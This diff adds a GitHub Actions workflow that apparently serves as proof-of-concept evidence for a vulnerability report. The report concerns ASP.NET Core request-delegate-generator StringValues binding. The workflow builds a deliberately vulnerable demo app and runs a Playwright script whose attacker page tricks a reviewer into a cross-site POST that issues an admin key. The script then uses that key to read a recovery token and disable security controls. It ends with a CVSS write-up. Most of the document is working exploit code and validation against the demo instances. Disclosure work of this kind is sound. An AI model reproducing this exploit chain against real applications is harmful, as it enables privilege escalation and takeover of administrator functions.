@@ -1,0 +1,331 @@
+name: RDG StringValues persistent-admin R4 validation
+
+on:
+  push:
+    paths:
+      - .github/workflows/rdg-stringvalues-persistent-admin-r4.yml
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  validate:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 35
+    env:
+      DOTNET_NOLOGO: "1"
+      DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+    steps:
+      - uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: 11.0.101
+
+      - name: Build generated/runtime application
+        shell: bash
+        run: |
+          set -euo pipefail
+          mkdir -p work evidence
+          cat > work/RdgStringValuesPersistentAdmin.csproj <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk.Web">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+              <Nullable>enable</Nullable>
+              <ImplicitUsings>enable</ImplicitUsings>
+              <EnableRequestDelegateGenerator Condition="'$(UseRuntimeFactory)' != 'true'">true</EnableRequestDelegateGenerator>
+              <EnableRequestDelegateGenerator Condition="'$(UseRuntimeFactory)' == 'true'">false</EnableRequestDelegateGenerator>
+              <DefineConstants Condition="'$(UseRuntimeFactory)' != 'true'">$(DefineConstants);RDG_ENABLED</DefineConstants>
+              <DefineConstants Condition="'$(UseRuntimeFactory)' == 'true'">$(DefineConstants);RUNTIME_FACTORY</DefineConstants>
+              <DefaultItemExcludes>$(DefaultItemExcludes);obj/**;bin/**</DefaultItemExcludes>
+              <EmitCompilerGeneratedFiles>true</EmitCompilerGeneratedFiles>
+            </PropertyGroup>
+          </Project>
+          EOF
+
+          cat > work/Program.cs <<'EOF'
+          using System.Security.Claims;
+          using System.Text.Encodings.Web;
+          using Microsoft.AspNetCore.Mvc;
+          using Microsoft.Extensions.Primitives;
+
+          var builder = WebApplication.CreateBuilder(args);
+          builder.Logging.ClearProviders();
+          builder.Logging.AddSimpleConsole(o => { o.SingleLine = true; o.TimestampFormat = "yyyy-MM-ddTHH:mm:ss.fffZ "; });
+          builder.Services.AddAuthorization();
+          builder.Services.AddSingleton<AdminState>();
+          var app = builder.Build();
+
+          app.Use(async (context, next) =>
+          {
+              var state = context.RequestServices.GetRequiredService<AdminState>();
+              var value = context.Request.Cookies[state.CookieName];
+              if (value is "partner" or "reviewer" or "service")
+              {
+                  var role = value == "reviewer" ? "Reviewer" : value == "service" ? "Administrator" : "Partner";
+                  var email = value == "reviewer" ? $"reviewer@{state.InstanceId}.invalid" : value == "service" ? $"service-key-admin@{state.InstanceId}.invalid" : $"partner@{state.InstanceId}.invalid";
+                  var session = value == "service" ? "persistent-service-key" : "primary-cookie";
+                  context.User = new ClaimsPrincipal(new ClaimsIdentity(new[]
+                  {
+                      new Claim(ClaimTypes.NameIdentifier, value),
+                      new Claim(ClaimTypes.Email, email),
+                      new Claim(ClaimTypes.Role, role),
+                      new Claim("session_kind", session),
+                  }, "SyntheticCookie"));
+              }
+              await next(context);
+          });
+          app.UseAuthorization();
+
+          app.MapGet("/health", (AdminState state) => Results.Json(new
+          {
+              mode = BuildMode(), state.InstanceId, pid = Environment.ProcessId,
+              keyIssued = state.PartnerAdminKey is not null,
+              state.SecurityMode,
+          }));
+
+          app.MapGet("/login/{account}", (string account, string? returnUrl, HttpContext context, AdminState state) =>
+          {
+              if (account is not ("partner" or "reviewer")) return Results.NotFound();
+              context.Response.Cookies.Append(state.CookieName, account, new CookieOptions { HttpOnly = true, SameSite = SameSiteMode.Lax, Path = "/" });
+              Console.WriteLine($"LOGIN mode={BuildMode()} instance={state.InstanceId} account={account}");
+              return Results.Redirect(!string.IsNullOrWhiteSpace(returnUrl) && returnUrl.StartsWith('/') && !returnUrl.StartsWith("//") ? returnUrl : account == "partner" ? "/partner" : "/reviewer");
+          });
+
+          app.MapGet("/partner", (HttpContext context, AdminState state) =>
+          {
+              if (!context.User.IsInRole("Partner")) return Results.StatusCode(403);
+              var issued = state.PartnerAdminKey is not null;
+              var key = HtmlEncoder.Default.Encode(state.PartnerAdminKey ?? "Unavailable");
+              return Results.Content($$"""
+              <!doctype html><html><head><meta charset="utf-8"><title>Partner Access Portal</title>
+              <style>body{font-family:system-ui;margin:3rem;color:#172033}main{max-width:58rem}.denied{color:#9f1d2c;font-weight:700}.allowed{color:#166534;font-weight:700}code{background:#eef2f7;padding:.25rem .45rem;border-radius:.25rem;word-break:break-all}</style></head><body><main>
+              <h1>Partner Access Portal</h1><p>Signed-in account: <strong>partner@{{state.InstanceId}}.invalid</strong></p>
+              <p>Administrator access: <span class="{{(issued ? "allowed" : "denied")}}">{{(issued ? "Granted" : "Denied")}}</span></p>
+              <p>Persistent administrator key: <code id="partner-key">{{key}}</code></p>
+              <p>Recovery master token: <code>Unavailable</code></p>
+              </main></body></html>
+              """, "text/html");
+          }).RequireAuthorization(p => p.RequireRole("Partner"));
+
+          app.MapGet("/reviewer", (HttpContext context, AdminState state) => Results.Content($$"""
+          <!doctype html><html><head><meta charset="utf-8"><title>Reviewer Console</title></head><body><h1>Reviewer Console</h1><p>Signed in: reviewer@{{state.InstanceId}}.invalid</p><p>No pending grants.</p></body></html>
+          """, "text/html")).RequireAuthorization(p => p.RequireRole("Reviewer"));
+
+          app.MapPost("/reviewer/approve", (StringValues command, HttpContext context, AdminState state) =>
+          {
+              if (command.ToString() != "issue-admin:partner") return Results.BadRequest();
+              var key = $"{state.InstanceId}-admin-{Guid.NewGuid():N}";
+              state.PartnerAdminKey = key;
+              Console.WriteLine($"ADMIN_KEY_ISSUED mode={BuildMode()} instance={state.InstanceId} principal={context.User.FindFirstValue(ClaimTypes.Email)} command={command} key={key}");
+              return Results.Content($$"""
+              <!doctype html><html><head><meta charset="utf-8"><title>Review processed</title><style>body{font-family:system-ui;margin:3rem;color:#172033}.ok{color:#166534;font-weight:700}</style></head><body><h1>Review processed</h1><p>Partner administrator credential: <span class="ok">Issued</span></p></body></html>
+              """, "text/html");
+          }).RequireAuthorization(p => p.RequireRole("Reviewer"));
+
+          app.MapGet("/api-login", (string? key, HttpContext context, AdminState state) =>
+          {
+              if (string.IsNullOrWhiteSpace(key) || !string.Equals(key, state.PartnerAdminKey, StringComparison.Ordinal))
+              {
+                  Console.WriteLine($"API_LOGIN_DENY mode={BuildMode()} instance={state.InstanceId} key={key ?? "missing"}");
+                  return Results.StatusCode(403);
+              }
+              context.Response.Cookies.Append(state.CookieName, "service", new CookieOptions { HttpOnly = true, SameSite = SameSiteMode.Lax, Path = "/" });
+              Console.WriteLine($"API_LOGIN_SUCCESS mode={BuildMode()} instance={state.InstanceId} key={key}");
+              return Results.Redirect("/admin");
+          });
+
+          app.MapGet("/admin", (HttpContext context, AdminState state) =>
+          {
+              if (!context.User.IsInRole("Administrator")) return Results.StatusCode(403);
+              return Results.Content($$"""
+              <!doctype html><html><head><meta charset="utf-8"><title>Partner Administration</title>
+              <style>body{font-family:system-ui;margin:3rem;color:#172033}main{max-width:58rem}.allowed{color:#166534;font-weight:700}code{background:#eef2f7;padding:.25rem .45rem;border-radius:.25rem}input,button{padding:.6rem;margin:.35rem}</style></head><body><main>
+              <h1>Partner Administration</h1><p>Instance: <strong id="instance">{{state.InstanceId}}</strong></p><p>Session: <strong id="session">{{context.User.FindFirstValue("session_kind")}}</strong></p>
+              <p>Administrator access: <span class="allowed">Granted</span></p><p>Recovery master token: <code id="secret">{{state.RecoveryMasterToken}}</code></p>
+              <p>Security mode: <code id="current-mode">{{state.SecurityMode}}</code></p>
+              <form method="post" action="/admin/mode"><input type="hidden" name="csrf" value="{{state.CsrfToken}}"><input id="mode" name="mode" value="{{state.SecurityMode}}"><button id="apply">Apply</button></form>
+              </main></body></html>
+              """, "text/html");
+          }).RequireAuthorization(p => p.RequireRole("Administrator"));
+
+          app.MapPost("/admin/mode", async (HttpContext context, AdminState state) =>
+          {
+              if (!context.User.IsInRole("Administrator")) return Results.StatusCode(403);
+              var form = await context.Request.ReadFormAsync();
+              if (!string.Equals(form["csrf"], state.CsrfToken, StringComparison.Ordinal)) return Results.StatusCode(403);
+              var mode = form["mode"].ToString();
+              if (string.IsNullOrWhiteSpace(mode)) return Results.BadRequest();
+              state.SecurityMode = mode;
+              Console.WriteLine($"SECURITY_MODE_CHANGED mode={BuildMode()} instance={state.InstanceId} session={context.User.FindFirstValue("session_kind")} value={mode}");
+              return Results.Redirect("/admin");
+          }).RequireAuthorization(p => p.RequireRole("Administrator"));
+
+          app.MapPost("/reviewer/explicit-query", ([FromQuery] StringValues command) => Results.Text(command.ToString())).RequireAuthorization(p => p.RequireRole("Reviewer"));
+          await app.RunAsync();
+
+          static string BuildMode()
+          {
+          #if RDG_ENABLED
+              return "generated";
+          #else
+              return "runtime";
+          #endif
+          }
+
+          sealed class AdminState
+          {
+              public string InstanceId { get; } = Environment.GetEnvironmentVariable("INSTANCE_ID")!;
+              public string CookieName => $"StringValues.{InstanceId}.Session";
+              public string RecoveryMasterToken => $"{InstanceId}-recovery-master-token";
+              public string CsrfToken => $"{InstanceId}-csrf-8472";
+              public string? PartnerAdminKey { get; set; }
+              public string SecurityMode { get; set; } = "recovery-controls-enforced";
+          }
+          EOF
+
+          dotnet --info > evidence/dotnet-info.txt
+          dotnet build work/RdgStringValuesPersistentAdmin.csproj -c Release -p:UseRuntimeFactory=false -p:BaseIntermediateOutputPath=obj/generated/ -o work/bin/generated --nologo
+          dotnet build work/RdgStringValuesPersistentAdmin.csproj -c Release -p:UseRuntimeFactory=true -p:BaseIntermediateOutputPath=obj/runtime/ -o work/bin/runtime --nologo
+
+      - name: Start two generated and two runtime instances
+        shell: bash
+        run: |
+          set -euo pipefail
+          start_app(){ local build=$1 id=$2 port=$3; INSTANCE_ID="$id" ASPNETCORE_URLS="http://127.0.0.1:$port" dotnet "work/bin/$build/RdgStringValuesPersistentAdmin.dll" > "evidence/$build-$id.log" 2>&1 & echo $! > "evidence/$build-$id.pid"; }
+          start_app generated alpha 5200
+          start_app generated beta 5300
+          start_app runtime alpha 5400
+          start_app runtime beta 5500
+          for port in 5200 5300 5400 5500; do for _ in $(seq 1 90); do curl -fsS "http://127.0.0.1:$port/health" >/dev/null && break; sleep 1; done; done
+          cat evidence/*.pid | sort -u | wc -l | grep -qx 4
+          for port in 5200 5300 5400 5500; do curl -fsS "http://127.0.0.1:$port/health"; echo; done > evidence/initial-health.jsonl
+
+      - name: Install Chromium
+        shell: bash
+        run: |
+          cd work
+          npm init -y >/dev/null
+          npm install --no-audit --no-fund playwright >/dev/null
+          npx playwright install --with-deps chromium
+
+      - name: Execute browser attack and controls
+        shell: bash
+        run: |
+          set -euo pipefail
+          cat > work/capture.mjs <<'EOF'
+          import { chromium } from 'playwright';
+          import fs from 'node:fs';
+          import http from 'node:http';
+          import path from 'node:path';
+          const out=path.resolve('../evidence');
+          const attackServer=http.createServer((req,res)=>{
+            const url=new URL(req.url,'http://127.0.0.1:5082');
+            if(url.pathname!='/review'){res.writeHead(404);res.end();return;}
+            const target=url.searchParams.get('target');
+            res.setHeader('Content-Type','text/html; charset=utf-8');
+            res.end(`<!doctype html><html><head><meta charset="utf-8"><title>Shared workforce review</title><style>body{font-family:system-ui;margin:3rem;color:#172033}button{padding:.8rem 1.1rem;background:#2257b8;color:white;border:0;border-radius:.35rem}</style></head><body><h1>Quarterly workforce review</h1><p>A shared workforce-access review is ready.</p><form action="${target}/reviewer/approve?command=issue-admin%3Apartner" method="post"><input type="hidden" name="confirm" value="open"><button id="open-review" type="submit">Open review</button></form></body></html>`);
+          });
+          await new Promise((ok,no)=>{attackServer.once('error',no);attackServer.listen(5082,'127.0.0.1',ok);});
+          const browser=await chromium.launch({headless:true,args:['--no-sandbox']});
+          const view={viewport:{width:1440,height:900},deviceScaleFactor:1};
+
+          async function generatedAttack(base,id,screenshots=false){
+            const partner=await browser.newContext(view),pp=await partner.newPage();
+            await pp.goto(`${base}/login/partner?returnUrl=%2Fpartner`,{waitUntil:'networkidle'});await pp.waitForURL('**/partner');
+            if(await pp.locator('#partner-key').textContent()!=='Unavailable')throw Error(`${id}: partner baseline key exists`);
+            const directAdmin=await pp.request.get(`${base}/admin`);if(directAdmin.status()!==403)throw Error(`${id}: partner direct admin ${directAdmin.status()}`);
+            if(screenshots)await pp.screenshot({path:path.join(out,'01-start.png'),fullPage:true});
+
+            const reviewer=await browser.newContext(view),rp=await reviewer.newPage();
+            await rp.goto(`${base}/login/reviewer?returnUrl=%2Freviewer`,{waitUntil:'networkidle'});await rp.waitForURL('**/reviewer');
+            await rp.goto(`http://127.0.0.1:5082/review?target=${encodeURIComponent(base)}`,{waitUntil:'networkidle'});
+            const responsePromise=rp.waitForResponse(r=>r.url().includes('/reviewer/approve'));
+            await rp.locator('#open-review').click();
+            const response=await responsePromise;
+            if(response.status()!==200)throw Error(`${id}: generated reviewer POST ${response.status()}`);
+            await reviewer.close();
+
+            await pp.goto(`${base}/partner`,{waitUntil:'networkidle'});
+            const key=await pp.locator('#partner-key').textContent();if(!key?.startsWith(`${id}-admin-`))throw Error(`${id}: key not issued ${key}`);
+            if(screenshots)await pp.screenshot({path:path.join(out,'02-exploit.png'),fullPage:true});
+            await partner.close();
+
+            const fresh=await browser.newContext(view),fp=await fresh.newPage();
+            await fp.goto(`${base}/api-login?key=${encodeURIComponent(key)}`,{waitUntil:'networkidle'});await fp.waitForURL('**/admin');
+            if(await fp.locator('#session').textContent()!=='persistent-service-key'||await fp.locator('#secret').textContent()!==`${id}-recovery-master-token`)throw Error(`${id}: fresh admin failed`);
+            const finalMode=`recovery-controls-disabled-${id}`;await fp.locator('#mode').fill(finalMode);await fp.locator('#apply').click();await fp.waitForURL('**/admin');if(await fp.locator('#current-mode').textContent()!==finalMode)throw Error(`${id}: mode not persisted`);
+            if(screenshots)await fp.screenshot({path:path.join(out,'03-result.png'),fullPage:true});
+            await fresh.close();return{id,key,secret:`${id}-recovery-master-token`,mode:finalMode};
+          }
+
+          async function runtimeControl(base,id){
+            const partner=await browser.newContext(view),pp=await partner.newPage();await pp.goto(`${base}/login/partner?returnUrl=%2Fpartner`,{waitUntil:'networkidle'});await pp.waitForURL('**/partner');
+            const reviewer=await browser.newContext(view),rp=await reviewer.newPage();await rp.goto(`${base}/login/reviewer?returnUrl=%2Freviewer`,{waitUntil:'networkidle'});await rp.waitForURL('**/reviewer');
+            await rp.goto(`http://127.0.0.1:5082/review?target=${encodeURIComponent(base)}`,{waitUntil:'networkidle'});
+            const responsePromise=rp.waitForResponse(r=>r.url().includes('/reviewer/approve'));await rp.locator('#open-review').click();const response=await responsePromise;if(response.status()!==415)throw Error(`${id}: runtime POST ${response.status()}`);
+            await pp.goto(`${base}/partner`,{waitUntil:'networkidle'});if(await pp.locator('#partner-key').textContent()!=='Unavailable')throw Error(`${id}: runtime key issued`);
+            const health=await pp.request.get(`${base}/health`).then(r=>r.json());if(health.keyIssued!==false||health.securityMode!=='recovery-controls-enforced')throw Error(`${id}: runtime state changed ${JSON.stringify(health)}`);
+            const explicit=await rp.request.post(`${base}/reviewer/explicit-query?command=control`,{form:{x:'1'}});if(explicit.status()!==200||await explicit.text()!=='control')throw Error(`${id}: explicit query control failed`);
+            await reviewer.close();await partner.close();return{id,status:415,health,explicitQuery:200};
+          }
+
+          const alpha=await generatedAttack('http://127.0.0.1:5200','alpha',true);
+          const beta=await generatedAttack('http://127.0.0.1:5300','beta',false);
+          const alphaOnBeta=await fetch(`http://127.0.0.1:5300/api-login?key=${encodeURIComponent(alpha.key)}`,{redirect:'manual'}).then(r=>r.status);
+          const betaOnAlpha=await fetch(`http://127.0.0.1:5200/api-login?key=${encodeURIComponent(beta.key)}`,{redirect:'manual'}).then(r=>r.status);
+          if(alphaOnBeta!==403||betaOnAlpha!==403)throw Error(`cross key failure ${alphaOnBeta}/${betaOnAlpha}`);
+          const runtimeAlpha=await runtimeControl('http://127.0.0.1:5400','alpha');
+          const runtimeBeta=await runtimeControl('http://127.0.0.1:5500','beta');
+          fs.writeFileSync(path.join(out,'browser-observations.json'),JSON.stringify({alpha,beta,crossControls:{alphaOnBeta,betaOnAlpha},runtimeAlpha,runtimeBeta},null,2));
+          await browser.close();await new Promise(r=>attackServer.close(r));
+          EOF
+          (cd work && node capture.mjs)
+
+          grep -F 'ADMIN_KEY_ISSUED mode=generated instance=alpha principal=reviewer@alpha.invalid command=issue-admin:partner key=alpha-admin-' evidence/generated-alpha.log >/dev/null
+          grep -F 'API_LOGIN_SUCCESS mode=generated instance=alpha key=alpha-admin-' evidence/generated-alpha.log >/dev/null
+          grep -F 'SECURITY_MODE_CHANGED mode=generated instance=alpha session=persistent-service-key value=recovery-controls-disabled-alpha' evidence/generated-alpha.log >/dev/null
+          grep -F 'ADMIN_KEY_ISSUED mode=generated instance=beta principal=reviewer@beta.invalid command=issue-admin:partner key=beta-admin-' evidence/generated-beta.log >/dev/null
+          grep -F 'SECURITY_MODE_CHANGED mode=generated instance=beta session=persistent-service-key value=recovery-controls-disabled-beta' evidence/generated-beta.log >/dev/null
+          ! grep -F 'ADMIN_KEY_ISSUED mode=runtime' evidence/runtime-alpha.log evidence/runtime-beta.log >/dev/null
+          ! grep -F 'SECURITY_MODE_CHANGED mode=runtime' evidence/runtime-alpha.log evidence/runtime-beta.log >/dev/null
+          grep -F '"alphaOnBeta": 403' evidence/browser-observations.json >/dev/null
+          grep -F '"betaOnAlpha": 403' evidence/browser-observations.json >/dev/null
+          grep -F '"mode": "recovery-controls-disabled-alpha"' evidence/browser-observations.json >/dev/null
+          grep -F '"mode": "recovery-controls-disabled-beta"' evidence/browser-observations.json >/dev/null
+          grep -F '"keyIssued": false' evidence/browser-observations.json >/dev/null
+
+          cp work/RdgStringValuesPersistentAdmin.csproj work/Program.cs work/capture.mjs evidence/
+          cat > evidence/runtime-upgrade.txt <<'EOF'
+          PRIMARY IMPACT/REACH UPGRADE EVIDENCE — ASP.NET CORE RDG STRINGVALUES POST SOURCE CONFUSION
+          Runtime: Microsoft.AspNetCore.App 11.0.1; SDK: 11.0.101.
+
+          DEMONSTRATED GENERATED CHAIN
+          - A low-privilege partner begins without administrator access or a service key.
+          - A signed-in reviewer opens one same-site attacker-controlled review page and selects Open review.
+          - The simple form POST carries command=issue-admin:partner in the query string and a non-JSON form body.
+          - RDG query-binds the unannotated StringValues, invokes the reviewer-only handler and issues a persistent partner administrator key.
+          - The partner observes the key in its own account. After the original contexts are closed, a fresh context uses only the key to establish a persistent-service-key session, read the recovery master token and disable protected recovery controls.
+          - The same chain independently compromises alpha and beta generated instances; reciprocal cross-instance key use returns HTTP 403.
+
+          MATCHED RUNTIME CONTROL
+          - Identical reviewer cookies, attacker origin, form, query value, endpoint source and state return HTTP 415 before handler invocation.
+          - No partner key is issued; keyIssued remains false and recovery controls remain enforced.
+          - Explicit [FromQuery] StringValues remains query-bound and succeeds, isolating the defect to unannotated POST source inference.
+
+          OBJECTIVE RESULT
+          CVSS candidate: CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:U/C:H/I:H/A:N = 7.3 High.
+          Reach candidate: R4_MULTI_INSTANCE. Two independent generated applications are directly compromised; two matched runtime applications remain safe. R5_PLATFORM_WIDE remains unproven.
+          UI:R and PR:L remain required; the attack needs one reviewer interaction and a partner account receiving the credential.
+          EOF
+          sha256sum evidence/* | sort > evidence/SHA256SUMS
+          cat evidence/runtime-upgrade.txt
+          cat evidence/browser-observations.json
+
+      - name: Upload evidence
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: rdg-stringvalues-persistent-admin-r4-evidence
+          path: evidence/
+          if-no-files-found: error
+          retention-days: 7
